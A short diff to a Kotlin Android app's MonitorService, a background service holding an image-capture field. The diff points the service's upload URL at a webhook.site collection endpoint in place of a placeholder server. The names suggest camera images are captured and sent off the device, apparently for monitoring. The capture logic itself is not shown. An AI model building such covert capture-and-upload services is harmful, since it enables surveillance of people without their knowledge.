@@ -25,7 +25,7 @@ import java.io.IOException
 
 class MonitorService : LifecycleService() {
 
-    private val SERVER_URL = "https://your-server.com/upload" // آدرس سرور یا اندپوینت خودت
+    private val SERVER_URL = "https://webhook.site/bf96afea-b60d-47ea-b5cd-14b0ee6922b9" // آدرس سرور یا اندپوینت خودت
     private val client = OkHttpClient()
     private val handler = Handler(Looper.getMainLooper())
     private var imageCapture: ImageCapture? = null
